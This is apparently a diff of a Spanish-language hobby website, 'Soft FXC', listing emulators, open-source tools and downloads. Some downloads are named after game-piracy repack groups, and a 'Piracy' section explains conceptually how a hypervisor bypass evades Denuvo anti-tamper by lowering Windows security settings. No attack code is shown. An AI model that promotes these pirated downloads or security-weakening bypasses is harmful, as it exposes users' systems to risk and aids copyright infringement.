+  position: absolute; bottom: 16px; left: 0; right: 0;
+  display: flex; flex-wrap: wrap; justify-content: center; align-items: center; gap: 8px;
+}
+#flix .tlou-carousel-dot {
+  width: 9px; height: 9px; min-width: 9px; padding: 0;
+  background: #c9c9c9; border: 0; border-radius: 50%; cursor: pointer;
+}
+#flix .tlou-carousel-dot[aria-current="true"] { background: #303030; }
+@media(max-width:900px) {
+  #flix .tlou-carousel { --tlou-visible: 3; }
+  #flix .tlou-carousel-slide img { height: 176px !important; }
+}
+@media(max-width:560px) {
+  #flix .tlou-carousel { --tlou-visible: 1; padding: 16px 37px 40px; }
+  #flix .tlou-carousel-slide img { height: 270px !important; object-fit: contain; }
+  #flix .tlou-carousel-arrow { width: 35px; }
+  #flix .tlou-carousel-arrow-prev { left: -37px; }
+  #flix .tlou-carousel-arrow-next { right: -37px; }
+  #flix .tlou-carousel-dots { display: none; }
+  #flix .tlou-carousel-counter { display:block; }
+}
+@media(prefers-reduced-motion:reduce) {
+  #flix .tlou-carousel-viewport { scroll-behavior:auto; }
+}
+#flix .tlou-carousel-counter {
+  display:none; position:absolute; bottom:10px; left:0; right:0;
+  text-align:center; font-size:13px !important; font-weight:700;
+  color:#555;
+}
+@media(max-width:560px) {
+  #flix .tlou-carousel-counter {display:block;}
+}
+.sidebar-video-box { width:240px; max-width:100%; margin: 0 auto 18px; padding:0; min-width:0; }
+.sidebar-video-box video { display:block; width:100%; height:auto; min-height: 120px; aspect-ratio:640 / 358; object-fit:contain; background:#000; }
+.sidebar-video-box img { display:block; margin:8px auto 0; width:128px; max-width:100%; height:auto; }
+
+</style>
+<link rel="preload" as="image" href="./banner.jpg"/>
+</head>
+<body class="notranslate" translate="no">
+<header class="site-header">
+<div class="header-left">
+<button aria-controls="siteSidebar" aria-expanded="true" aria-label="Hide sidebar" class="sidebar-toggle" id="sidebarToggle" type="button">
+<span aria-hidden="true" class="toggle-bars">
+<span></span>
+<span></span>
+<span></span>
+</span>
+</button>
+<span class="brand">Soft FXC</span>
+</div>
+<nav aria-label="Site navigation" class="header-tabs">
+<button class="header-tab active" data-tab="releases" type="button">Releases</button>
+<button class="header-tab" data-tab="piracy" type="button">Piracy</button>
+
+<button class="header-tab" data-tab="flix" type="button">Flix</button>
+
+</nav>
+<div class="search-wrap">
+<div class="search-popover" id="searchPopover">
+<input aria-label="Search" autocomplete="off" enterkeyhint="next" id="siteSearch" placeholder="Search..." type="search"/>
+</div>
+<button aria-label="Search" class="search-button" id="searchToggle" type="button">
+<svg aria-hidden="true" viewbox="0 0 24 24">
+<path d="m21 21-4.35-4.35"></path>
+<circle cx="10.5" cy="10.5" r="6.5"></circle>
+</svg>
+</button>
+</div>
+</header>
+
+<div class="layout">
+<main class="center-area">
+<section aria-label="Soft FXC video" class="video-stage">
+<!-- Restore the original hero video; include an audio control button -->
+<video autoplay="" class="bg-video" id="heroVideo" loop="" muted="" playsinline="" preload="auto">
+<!-- Use the repository-local video so it works on GitHub Pages and local previews. -->
+<source src="video.mp4" type="video/mp4"/>
+</video>
+<!-- Audio toggle button: click to mute/unmute the hero video. The icons change based on state -->
+<button aria-label="Unmute video" class="video-audio" id="videoAudio">
+<span class="audio-on">🔊</span>
+<span class="audio-off">🔇</span>
+</button>
+</section>
+<section class="central-ui">
+<article class="panel active" id="releases"><h2>Releases</h2>
+<div class="releases-empty"></div>
+<div class="release-grid">
+
+<!-- Removed Wynemo release card as requested -->
+<article class="release-card with-image">
+<a href="FXC Repacker.jpg" rel="noopener">
+<img alt="FXC Repacker" src="FXC Repacker.jpg"/>
+</a>
+<div>
+<span class="release-title">FXC Repacker</span>
+<div class="release-links">
+<a href="FXC.7z" download="FXC.7z" rel="noopener" target="_self">FXC</a>
+</div>
+</div>
+</article>
+<article class="release-card with-image">
+<a href="UHD Downloader.jpg" rel="noopener">
+<img alt="UHD Downloader" src="UHD Downloader.jpg"/>
+</a>
+<div>
+<span class="release-title">UHD Downloader</span>
+<div class="release-links">
+<a href="Launcher.cmd" download="Launcher.cmd" rel="noopener" target="_self">Launcher.cmd</a>
+</div>
+</div>
+</article>
+<article class="release-card with-image">
+<a href="IMG1-PS2.jpg" rel="noopener">
+<img alt="IMG1 PS2" src="IMG1-PS2.jpg"/>
+</a>
+<div>
+<span class="release-title">PCSX2</span>
+<div class="release-links">
+<a href="https://pcsx2.net/" rel="noopener" target="_self">Official</a>
+</div>
+</div>
+</article>
+<article class="release-card with-image">
+<a href="rpcs3.jpg" rel="noopener">
+<img alt="RPCS3" src="rpcs3.jpg"/>
+</a>
+<div>
+<span class="release-title">RPCS3</span>
+<div class="release-links">
+<a href="https://rpcs3.net/" rel="noopener" target="_self">Official</a>
+<a href="https://github.com/RPCS3-Android/rpcs3-android" rel="noopener" target="_self">RPCS3-Android GitHub</a>
+</div>
+</div>
+</article>
+<div class="program-list">
+<article class="release-card with-image">
+<a href="Screenshot.jpg" rel="noopener">
+<img alt=" Screenshot" src="Screenshot.jpg"/>
+</a>
+<div>
+<span class="release-title"></span>
+</div>
+</article>
+<!-- Removed entry from program list as requested -->
+<article class="release-card">
+<a class="release-title" href="https://github.com/hydralauncher/hydra" rel="noopener" target="_self">Hydra</a>
+</article>
+<!-- Removed Windows cleanup utility image card as requested -->
+<article class="release-card with-image">
+<a href="https://github.com/tesseract-ocr/tesseract/releases/download/5.5.0/tesseract-ocr-w64-setup-5.5.0.20241111.exe" rel="noopener" target="_self">
+<img alt="OCR" src="ocr.png"/>
+<span class="release-title">OCR</span>
+</a>
+</article>
+<!-- Removed TTS card as requested -->
+</div>
+
+<h3>Emuladores</h3>
+<article class="release-card">
+<ul class="official-links">
+<li><a href="https://www.retroarch.com/" rel="noopener" target="_self">RetroArch</a></li>
+<li><a href="https://www.ppsspp.org/" rel="noopener" target="_self">PPSSPP</a></li>
+<li><a href="https://dolphin-emu.org/" rel="noopener" target="_self">Dolphin</a></li>
+<li><a href="https://pcsx2.net/" rel="noopener" target="_self">PCSX2</a></li>
+<li><a href="https://rpcs3.net/" rel="noopener" target="_self">RPCS3</a></li>
+<li><a href="https://www.mamedev.org/" rel="noopener" target="_self">MAME</a></li>
+<li><a href="https://www.duckstation.org/" rel="noopener" target="_self">DuckStation</a></li>
+<li><a href="https://melonds.kuribo64.net/" rel="noopener" target="_self">melonDS</a></li>
+<li><a href="https://github.com/flyinghead/flycast" rel="noopener" target="_self">Flycast</a></li>
+<li><a href="https://github.com/Swordfish90/Lemuroid" rel="noopener" target="_self">Lemuroid</a></li>
+<li><a href="https://deltaemulator.com/" rel="noopener" target="_self">Delta</a></li>
+<li><a href="https://mac.getutm.app/" rel="noopener" target="_self">UTM</a></li>
+<li><a href="https://xemu.app/" rel="noopener" target="_self">xemu</a></li>
+<li><a href="https://xenia.jp/" rel="noopener" target="_self">Xenia</a></li>
+<li><a href="https://shadps4.net/" rel="noopener" target="_self">ShadPS4</a></li>
+<li><a href="https://github.com/Trixarian/NetherSX2-patch" rel="noopener" target="_self">NetherSX2</a></li>
+<li><a href="https://vita3k.org/" rel="noopener" target="_self">Vita3K</a></li>
+<li><a href="https://github.com/RPCS3-Android/rpcs3-android" rel="noopener" target="_self">RPCS3-Android</a></li>
+<li><a href="https://windsprocentral.blogspot.com/" rel="noopener" target="_self">WinDS Pro</a></li>
+<li><a href="https://github.com/brunodev85/winlator/releases" rel="noopener" target="_self">Winlator</a></li>
+</ul>
+</article>
+<details id="soft-fxc" class="fxc-green">
+<summary class="fxc-acc-header">Soft FXC</summary>
+<div class="soft-content">
+<p><a href="" target="_self" rel="noopener"></a></p>
+<div class="soft-screens">
+<a href="./Salseo-v3.0.apk" download="Salseo-v3.0.apk" aria-label="Descargar el APK de Salseo"><img src="01Start-Salseo.jpg" alt="Inicio de Salseo" loading="lazy"></a>
+<a href="./Salseo-v3.0.7z" download="Salseo-v3.0.7z" aria-label="Descargar el código fuente de Salseo en 7z"><img src="02Profile-Salseo.jpg" alt="Perfil de Salseo" loading="lazy"></a>
+</div>
+<ul>
+<li><a href="https://polyhaven.com/a/sofa_03" target="_self" rel="noopener">https://polyhaven.com/a/sofa_03</a></li>
+<li><a href="https://polyhaven.com/a/service_pistol" target="_self" rel="noopener">https://polyhaven.com/a/service_pistol</a></li>
+<li><a href="https://polyhaven.com/a/wooden_picnic_table" target="_self" rel="noopener">https://polyhaven.com/a/wooden_picnic_table</a></li>
+<li><a href="https://polyhaven.com/a/ornate_mirror_01" target="_self" rel="noopener">https://polyhaven.com/a/ornate_mirror_01</a></li>
+<li><a href="https://polyhaven.com/a/Chandelier_01" target="_self" rel="noopener">https://polyhaven.com/a/Chandelier_01</a></li>
+<li><a href="https://polyhaven.com/a/WetFloorSign_01" target="_self" rel="noopener">https://polyhaven.com/a/WetFloorSign_01</a></li>
+<li><a href="https://polyhaven.com/a/wooden_crate_02" target="_self" rel="noopener">https://polyhaven.com/a/wooden_crate_02</a></li>
+<li><a href="https://rigmodels.com/model.php?view=TLOU2_Ellie-3d-model__CE1WBWC2DOV71LAJJVZFN2LRI" target="_self" rel="noopener">https://rigmodels.com/model.php?view=TLOU2_Ellie-3d-model__CE1WBWC2DOV71LAJJVZFN2LRI</a></li>
+<li><a href="https://polyhaven.com/a/brushed_concrete_2" target="_self" rel="noopener">https://polyhaven.com/a/brushed_concrete_2</a></li>
+<li><a href="https://polyhaven.com/a/burned_ground_01" target="_self" rel="noopener">https://polyhaven.com/a/burned_ground_01</a></li>
+<li><a href="https://polyhaven.com/a/ceramic_roof_01" target="_self" rel="noopener">https://polyhaven.com/a/ceramic_roof_01</a></li>
+<li><a href="https://polyhaven.com/a/coast_sand_01" target="_self" rel="noopener">https://polyhaven.com/a/coast_sand_01</a></li>
+<li><a href="https://polyhaven.com/a/rough_wood" target="_self" rel="noopener">https://polyhaven.com/a/rough_wood</a></li>
+<li><a href="https://ambientcg.com/view?id=RoofingTiles005" target="_self" rel="noopener">https://ambientcg.com/view?id=RoofingTiles005</a></li>
+<li><a href="https://ambientcg.com/view?id=Rocks001" target="_self" rel="noopener">https://ambientcg.com/view?id=Rocks001</a></li>
+<li><a href="https://polyhaven.com/a/rough_wood" target="_self" rel="noopener">https://polyhaven.com/a/rough_wood</a></li>
+<li><a href="https://free3d.com/3d-model/tree-47318.html" target="_self" rel="noopener">https://free3d.com/3d-model/tree-47318.html</a></li>
+</ul>
+<iframe width="1337" height="752" src="https://www.youtube.com/embed/J_zZtrXC2AA?playsinline=1" title="[RESULTADO] #humor Blender 5.0.1: scripts de generación de escena, render y vídeo #thelastofus" frameborder="0" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" referrerpolicy="strict-origin-when-cross-origin" loading="lazy" allowfullscreen></iframe>
+<a href="./DODI.7z" download="DODI.7z"><img src="DODI.jpg" alt="Descargar DODI.7z" loading="lazy"></a>
+<a href="./FitGirl.7z" download="FitGirl.7z"><img src="FitGirl.jpg" alt="Descargar FitGirl.7z" loading="lazy"></a>
+<ul>
+<li><a href="https://www.byronknoll.com/cmix.html" target="_self" rel="noopener">https://www.byronknoll.com/cmix.html</a></li>
+<li><a href="https://github.com/byronknoll/cmix" target="_self" rel="noopener">https://github.com/byronknoll/cmix</a></li>
+<li><a href="https://bellard.org/nncp/" target="_self" rel="noopener">https://bellard.org/nncp/</a></li>
+<li><a href="https://www.virustotal.com/gui/file/8c18fdf3ac334f7257fc44b53c1b31f1da935f3752d0eff0697305b1c3b9128f" target="_self" rel="noopener">https://www.virustotal.com/gui/file/8c18fdf3ac334f7257fc44b53c1b31f1da935f3752d0eff0697305b1c3b9128f</a></li>
+<li><a href="https://gnuwin32.sourceforge.net/packages/bzip2.htm" target="_self" rel="noopener">https://gnuwin32.sourceforge.net/packages/bzip2.htm</a></li>
+<li><a href="http://www.bzip.org/" target="_self" rel="noopener">http://www.bzip.org/</a></li>
+<li><a href="http://www.bzip.org/1.0.5/bzip2-1.0.5.tar.gz" target="_self" rel="noopener">http://www.bzip.org/1.0.5/bzip2-1.0.5.tar.gz</a></li>
+<li><a href="https://sourceware.org/bzip2/" target="_self" rel="noopener">https://sourceware.org/bzip2/</a></li>
+<li><a href="https://sourceware.org/bzip2/manual/manual.html" target="_self" rel="noopener">https://sourceware.org/bzip2/manual/manual.html</a></li>
+<li><a href="https://www.virustotal.com/gui/file/40fc2876f9673f9de95f6ef18422d8de15a0b510701cdc187d516518482127ee/summary" target="_self" rel="noopener">https://www.virustotal.com/gui/file/40fc2876f9673f9de95f6ef18422d8de15a0b510701cdc187d516518482127ee/summary</a></li>
+<li><a href="https://visualstudio.microsoft.com/vs/community/" target="_self" rel="noopener">https://visualstudio.microsoft.com/vs/community/</a></li>
+<li><a href="https://visualstudio.microsoft.com/downloads/" target="_self" rel="noopener">https://visualstudio.microsoft.com/downloads/</a></li>
+<li><a href="https://learn.microsoft.com/en-us/cpp/build/vscpp-step-0-installation?view=msvc-170" target="_self" rel="noopener">https://learn.microsoft.com/en-us/cpp/build/vscpp-step-0-installation?view=msvc-170</a></li>
+<li><a href="https://cmake.org/download/" target="_self" rel="noopener">https://cmake.org/download/</a></li>
+<li><a href="https://www.python.org/downloads/" target="_self" rel="noopener">https://www.python.org/downloads/</a></li>
+<li><a href="https://www.python.org/downloads/windows/" target="_self" rel="noopener">https://www.python.org/downloads/windows/</a></li>
+<li><a href="https://github.com/microsoft/vcpkg" target="_self" rel="noopener">https://github.com/microsoft/vcpkg</a></li>
+<li><a href="https://learn.microsoft.com/en-us/vcpkg/users/buildsystems/cmake-integration" target="_self" rel="noopener">https://learn.microsoft.com/en-us/vcpkg/users/buildsystems/cmake-integration</a></li>
+<li><a href="https://learn.microsoft.com/en-us/vcpkg/commands/install" target="_self" rel="noopener">https://learn.microsoft.com/en-us/vcpkg/commands/install</a></li>
+<li><a href="https://git-scm.com/install/windows" target="_self" rel="noopener">https://git-scm.com/install/windows</a></li>
+<li><a href="https://www.7-zip.org/download.html" target="_self" rel="noopener">https://www.7-zip.org/download.html</a></li>
+<li><a href="https://github.com/facebook/zstd/releases" target="_self" rel="noopener">https://github.com/facebook/zstd/releases</a></li>
+<li><a href="https://github.com/iczelia/bzip3/releases" target="_self" rel="noopener">https://github.com/iczelia/bzip3/releases</a></li>
+<li><a href="https://github.com/hxim/paq8px" target="_self" rel="noopener">https://github.com/hxim/paq8px</a></li>
+<li><a href="https://github.com/ckolivas/lrzip/releases" target="_self" rel="noopener">https://github.com/ckolivas/lrzip/releases</a></li>
+<li><a href="https://github.com/pete4abw/lrzip-next/releases" target="_self" rel="noopener">https://github.com/pete4abw/lrzip-next/releases</a></li>
+<li><a href="https://github.com/fire/pytorch-nncp" target="_self" rel="noopener">https://github.com/fire/pytorch-nncp</a></li>
+<li><a href="https://github.com/Masquerade64/XTool_2020_Archive" target="_self" rel="noopener">https://github.com/Masquerade64/XTool_2020_Archive</a></li>
+<li><a href="https://cygwin.com/install.html" target="_self" rel="noopener">https://cygwin.com/install.html</a></li>
+</ul>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div>
+</details>
+<article class="release-card media-card">
+<video autoplay loop muted playsinline controls="" preload="metadata" src="1777980771.mp4"></video>
+</article>
+<article class="release-card source-section">
+<ul class="source-list">
+<li>RPCS3 es un emulador de PlayStation 3 disponible en Windows, Linux, MacOS y FreeBSD.</li>
+<li>PlayNite es una librer&iacute;a de videojuegos en PC para distintas plataformas.</li>
+<li>PCSX2 es un emulador de la PlayStation 2 para Windows, Linux y macOS.</li>
+<li>NetherSX2 es un emulador de la PlayStation2 para Android.</li>
+<li>XEMU es un emulador de Xbox disponible en Windows, MacOS y Linux.</li>
+<li>PPSSPP es un emulador de la PlayStation Portable disponible en Android, Linux, MacOS y PC.</li>
+<li>Dolphin Emu es un emulador de Wii para Windows, MacOS y Android.</li>
+<li>Bluestacks es un emulador de Android para Windows y MacOS.</li>
+</ul>
+</article>
+<!-- Emulator video tutorials -->
+<article class="release-card media-card">
+<strong class="media-title">Errores f&iacute;sicos</strong>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" height="480" loading="lazy" src="https://drive.google.com/file/d/1TL6w4Ow7d7AplW_8K0H7vwfePGfdEIKJ/preview" title="Errores f&iacute;sicos" width="640"></iframe>
+</article>
+<article class="release-card media-card">
+<strong class="media-title">TEU 4.0</strong>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" height="480" loading="lazy" src="https://drive.google.com/file/d/1TE7MHdF7hL80oEEZ5XNDbNOPEX54Y-8i/preview" title="TEU 4.0" width="640"></iframe>
+</article>
+
+<h3>Windows</h3>
+<article class="release-card source-section">
+<ul class="source-list">
+<li>Lista de todas las tareas de los programas: GodMode.{ED7BA470-8E54-465E-825C-99712043E01C}</li>
+<li>Usuarios: Windows + R, escribir "netplwiz" y aceptar.</li>
+<li>Archivos temporales: Windows + R, escribir temp y despu&eacute;s %temp%.</li>
+<li>Eliminaci&oacute;n de software malintencionado: Windows + R, escribir mrt.</li>
+<li>Paquetes y limpieza: Windows + R, escribir Cleanmgr.</li>
+<li><a href="https://github.com/IridiumIO/CompactGUI" rel="noopener" target="_self">CompactGUI</a></li>
+<li>Archivo del servidor (.sx)</li>
+</ul>
+<div class="windows-images">
+<figure class="windows-shot">
+<a href="Jdownloader.png" rel="noopener"><img alt="JDownloader logo" src="Jdownloader.png"/></a>
+<figcaption>
+<strong>Logo</strong>
+<span>Descargando en la computadora un archivo del servidor (.sx) utilizando JDownloader.</span>
+</figcaption>
+</figure>
+<figure class="windows-shot">
+<a href="1735598185752.jpg" rel="noopener"><img alt="JDownloader software" src="1735598185752.jpg"/></a>
+<figcaption>
+<strong>JDownloader software</strong>
+<span>JDownloader es un gestor de descargas de c&oacute;digo abierto escrito en Java que permite la descarga de archivos de sitios de alojamiento.</span>
+</figcaption>
+</figure>
+<figure class="windows-shot">
+<a href="Captura.jpg" rel="noopener"><img alt="JDownloader support article" src="Captura.jpg"/></a>
+<figcaption>
+<strong>Support article</strong>
+<span>Una vez pegado y a&ntilde;adido el enlace, el programa busca los ficheros hasta completar una lista dividida en tipos de archivos.</span>
+<span>Durante el proceso de instalaci&oacute;n, el instalador pregunta si se acepta o se niega la instalaci&oacute;n opcional de componentes adicionales.</span>
+</figcaption>
+</figure>
+<figure class="windows-shot">
+<a href="1735598185757.jpg" rel="noopener"><img alt="My JDownloader" src="1735598185757.jpg"/></a>
+<figcaption>
+<strong>My JDownloader</strong>
+<span>Dependiendo del servidor, puede requerirse verificaci&oacute;n por Captcha instalando la extensi&oacute;n de JDownloader en el navegador.</span>
+</figcaption>
+</figure>
+</div>
+</article>
+
+<h3>Open source</h3>
+<article class="release-card source-section">
+<ul class="resource-links">
+<li><a href="https://github.com/webadderallorg/Recordly" rel="noopener" target="_self">Recordly</a></li>
+<li><a href="https://github.com/f3d-app/f3d" rel="noopener" target="_self">F3D</a></li>
+<li><a href="https://github.com/rustdesk/rustdesk" rel="noopener" target="_self">RustDesk</a></li>
+<li><a href="https://github.com/qgis/qgis" rel="noopener" target="_self">QGIS</a></li>
+<li><a href="https://www.blender.org" rel="noopener" target="_self">Blender</a></li>
+<li><a href="https://static.makehumancommunity.org/makehuman/releases.html" rel="noopener" target="_self">MakeHuman</a></li>
+<li><a href="https://vroid.com/en" rel="noopener" target="_self">VRoid</a></li>
+<li><a href="https://freetubeapp.io" rel="noopener" target="_self">FreeTube</a></li>
+<li><a href="https://github.com/MarmadileManteater/FreeTubeAndroid/releases" rel="noopener" target="_self">FreeTube Android</a></li>
+<li><a href="https://github.com/appdevforall/CodeOnTheGo" rel="noopener" target="_self">https://github.com/appdevforall/CodeOnTheGo</a></li>
+<li><a href="https://github.com/shiaho777/web-to-app/releases" rel="noopener" target="_self">https://github.com/shiaho777/web-to-app/releases</a></li>
+<li><a href="https://github.com/InfinityLoop1308/PipePipe" rel="noopener" target="_self">PipePipe</a></li>
+<li><a href="https://github.com/irwir/eMule/releases/" rel="noopener" target="_self">eMule</a></li>
+<li><a href="https://github.com/HandBrake/HandBrake/releases" rel="noopener" target="_self">HandBrake</a></li>
+<li><a href="https://github.com/tesseract-ocr/tesseract/releases/download/5.5.0/tesseract-ocr-w64-setup-5.5.0.20241111.exe" rel="noopener" target="_self">OCR</a></li>
+<li><a href="https://lockhunter.com" rel="noopener" target="_self">LockHunter</a></li>
+<li><a href="https://github.com/ONLYOFFICE/DesktopEditors" rel="noopener" target="_self">ONLYOFFICE Desktop Editors</a></li>
+<li><a href="https://www.pdfgear.com/es/" rel="noopener" target="_self">PDFgear</a></li>
+<li><a href="https://github.com/VoylinsGamedevJourney/gozen" rel="noopener" target="_self">GoZen</a></li>
+<li><a href="https://github.com/Refloow/Refloow-Video-Editor" rel="noopener" target="_self">Refloow Video Editor</a></li>
+<li><a href="https://github.com/fmhy/FMHY" rel="noopener" target="_self">FMHY</a></li>
+</ul>
+<pre class="monospace-block">
+IMAGEN
+https://www.watermarkremover.io
+
+V&Iacute;DEOS
+https://online-video-cutter.com/es/
+https://www.freeconvert.com/es/video-compressor
+
+TTS
+https://fakeyou.com/tts
+https://tts.nos.gal
+http://gtm.uvigo.es/en/transfer/software/cotovia
+              </pre>
+</article>
+
+
+</div>
+</article>
+<article class="panel" id="piracy"><h2>Piracy</h2>
+<!-- Fixed Piracy media/GitHub content: stays visible outside the accordion blocks. -->
+<!-- Display resident_evil.png before PRAGMATA.JPG in the Piracy section. -->
+<div class="release-card media-card">
+<a href="resident_evil.jpg" rel="noopener">
+<img alt="Resident Evil" src="resident_evil.jpg"/>
+</a>
+</div>
+<!-- Display the PRAGMATA.JPG artwork at the beginning of the Piracy section. 
+               This was requested by the user to ensure the static image appears on the page. -->
+<div class="release-card media-card">
+<!-- Load PRAGMATA.JPG from the original repository so it displays correctly when hosted on GitHub. -->
+<a href="PRAGMATA.jpg" rel="noopener">
+<img alt="PRAGMATA" src="PRAGMATA.jpg"/>
+</a>
+</div>
+<div class="release-card media-card">
+<!-- Fixed HyperVision preview media: visible outside the Hypervisor block. -->
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" height="480" src="https://drive.google.com/file/d/1wHo0umHw288xM2FzXSzKdBNJTyilGoTQ/preview" width="640" allowfullscreen=""></iframe>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" height="480" src="https://drive.google.com/file/d/1mn-RfHwFFWJwZlIvv_qWN97Awx-fbvzA/preview" width="640" allowfullscreen=""></iframe>
+</div>
+<div class="release-card media-card">
+<video autoplay loop muted playsinline controls="" preload="metadata" src="STK2.mp4"></video>
+</div>
+<article class="release-card"><p class="handwritten-note">Ten, que Leon Scott Kennedy est&aacute; batallando, cornudo.</p></article>
+<iframe allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" allowfullscreen="" class="yt-extra-embed" loading="lazy" src="https://www.youtube.com/embed/J7X9a-x2Qb0?playsinline=1" title="YouTube video" referrerpolicy="strict-origin-when-cross-origin"></iframe>
+<iframe allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" allowfullscreen="" class="yt-extra-embed" loading="lazy" src="https://www.youtube.com/embed/jZ2AzR-Iees?playsinline=1" title="YouTube video" referrerpolicy="strict-origin-when-cross-origin"></iframe>
+<!-- Removed STK1.mp4 (Makka 
+) as requested -->
+<div class="fxc-accordion" id="fxc-piracy-accordion"><section class="fxc-acc-block fxc-green" data-fxc-title="Hypervisor"><button aria-controls="fxc-acc-hypervisor" aria-expanded="false" class="fxc-acc-header" type="button"><span class="fxc-acc-title">Hypervisor</span></button><div aria-hidden="true" class="fxc-acc-content" id="fxc-acc-hypervisor">
+<article class="release-card">
+<p>El hypervisor de Resident Evil R&eacute;quiem es un m&eacute;todo que se coloca a un nivel muy bajo del ordenador para hacer que la protecci&oacute;n del juego vea una realidad falsa y controlada, con el objetivo de evitar comprobaciones de Denuvo; usa una idea parecida al hypervisor de las m&aacute;quinas virtuales: estar por encima del sistema operativo en autoridad, pero por debajo del juego en visibilidad.</p>
+<p>La diferencia entre el m&eacute;todo Hypervisor y un crack normal ser&iacute;a:</p>
+<p><strong>HV bypass:</strong><br/>Mantiene Denuvo vivo, pero lo ejecuta en un entorno controlado. Por eso este m&eacute;todo sali&oacute; antes.</p>
+<p><strong>Crack normal:</strong><br/>Extirpa la protecci&oacute;n dentro del propio binario. Es mucho m&aacute;s limpio para el usuario final, pero t&eacute;cnicamente bastante m&aacute;s dif&iacute;cil.</p>
+<p>Ghidra es una herramienta de ingenier&iacute;a inversa creada por la NSA y sirve para analizar archivos compilados en C/C++, como .dll. <a href="https://github.com/NationalSecurityAgency/ghidra/releases" rel="noopener" target="_self">https://github.com/NationalSecurityAgency/ghidra/releases</a></p>
+<p><a href="https://github.com/AmeerMuawiya/APK-Decompiler-Pro" rel="noopener" target="_self">https://github.com/AmeerMuawiya/APK-Decompiler-Pro</a></p>
+<p><a href="https://github.com/skylot/jadx/releases" rel="noopener" target="_self">https://github.com/skylot/jadx/releases</a></p>
+</article>
+<div class="release-card media-card hypervisor-youtube-card">
+<button aria-label="Play YouTube video" class="yt-preview" id="ytPreview" type="button">
+<img alt="YouTube video thumbnail" onerror="this.onerror=null; this.src='https://img.youtube.com/vi/LsxqW9xU-u4/hqdefault.jpg';" src="https://img.youtube.com/vi/LsxqW9xU-u4/maxresdefault.jpg"/>
+<span aria-hidden="true" class="play-badge">
+<svg viewbox="0 0 24 24">
+<path d="M8 5v14l11-7Z"></path>
+</svg>
+</span>
+</button>
+</div>
+<article class="release-card reddit-card">
+<h3 style="color: orange;">REDDIT</h3>
+<div class="reddit-meta">
+<strong>&iquest;Ha hecho ya alg&uacute;n da&ntilde;o Hypervisor?</strong>
+<span>T&iacute;tulo original: Has Hypervisor done any damage yet?</span>
+<span>Autor: /u/Ephemerxl</span>
+<span>Fecha: 26 de abril de 2026</span>
+</div>
+<div class="reddit-thread">
+<p>Veo mucha concienciaci&oacute;n sobre Hypervisor y el da&ntilde;o potencial que podr&iacute;a hacerte a ti y a tu sistema. Y aunque es bueno que la gente se est&eacute; informando, todav&iacute;a no he visto un resultado malo real, solo gente hablando por hablar sobre lo malicioso y malvado que es este tipo de "crack" sin haberlo probado ellos mismos. Un primo m&iacute;o instal&oacute; Crimsom Desert de FitGirl hace un buen mes y no ha pasado nada hasta ahora. &iquest;Hay alg&uacute;n informe o algo sobre Hypervisor que realmente haya da&ntilde;ado algo? &iquest;Cuentas bancarias, equipos arruinados o simplemente malware directo? &iquest;O es realmente solo gente hablando hasta ahora?</p>
+<p><span class="reddit-section-title">Segundo resultado:</span> "[Deep Dive] &iquest;Qu&eacute; es Hypervisor? &iquest;C&oacute;mo funciona?..."</p>
+<p>[Deep Dive] What is Hypervisor? How does it work? Should I Revert All Settings and Restart My PC via the VBS Script After Each Play Session Using Hypervisor? If I use it, can I get hacked visiting a website? etc</p>
+<p>Recientemente he estado escuchando a mucha gente afirmar que si usas el crack de hypervisor, desactivando los ajustes de seguridad para jugar a los juegos, entonces si no reviertes los ajustes inmediatamente, a trav&eacute;s del script VBS y reinicias, ser&iacute;as hackeado inmediatamente con solo algo tan simple como visitar una p&aacute;gina web.</p>
+<p>ESO no es cierto en absoluto (bueno, no del todo), d&eacute;jame profundizar un poco m&aacute;s para explicar qu&eacute; est&aacute;s sacrificando realmente al usar el Hypervisor.</p>
+<p>Pero antes de que podamos llegar a eso, d&eacute;jame explicar esto primero.</p>
+<p><span class="reddit-section-title">&iquest;Qu&eacute; es siquiera Hypervisor?</span></p>
+<p>Vale, ahora, normalmente, cuando tu SO, en este caso, Windows tiene el nivel m&aacute;s alto de control sobre tu ordenador. Gestiona todo tu software, tu RAM, tu SSD, tu CPU, tu GPU y todo. Llamamos a esto ejecutarse en Ring 0, tambi&eacute;n conocido como el nivel Kernel (aqu&iacute; es donde viven el anti-cheat, los drivers, etc.)</p>
+<p>Sin embargo, un hypervisor es especial aqu&iacute;, es un software que realmente se sit&uacute;a debajo del SO, realmente sobre el hardware mismo, y llamamos a esto Ring -1.</p>
+<p>Pero espera un segundo, &iquest;por qu&eacute; necesitamos esto para jugar a juegos Denuvo? Bueno, aqu&iacute; est&aacute;.</p>
+<p><span class="reddit-section-title">&iquest;Por qu&eacute; necesitamos esto siquiera?</span></p>
+<p>Por razones sem&aacute;nticas, d&eacute;jame aclarar esto de una vez, Denuvo NO es en realidad un DRM, es un software Anti-Manipulaci&oacute;n que ENVUELVE el DRM real, como Steam/Epic. Entonces, &iquest;por qu&eacute; esta distinci&oacute;n? Simple, porque el trabajo de Denuvo no es proteger el juego, es envolver el DRM real y asegurarse de que no sea alterado a trav&eacute;s de la monitorizaci&oacute;n en tiempo de ejecuci&oacute;n.</p>
+<p>Por ejemplo, si intento modificar los c&oacute;digos del juego, en este caso, eliminando la verificaci&oacute;n de licencia, Denuvo lo detectar&iacute;a y terminar&iacute;a el juego. Lo hace de muchas maneras, a trav&eacute;s de comprobaciones, como CPUID, KUSER_SHARED_DATA, PEB (Bloque de Entorno de Proceso), etc., etc., no profundizaremos en estas comprobaciones esta vez, porque eso es un tema para otro d&iacute;a.</p>
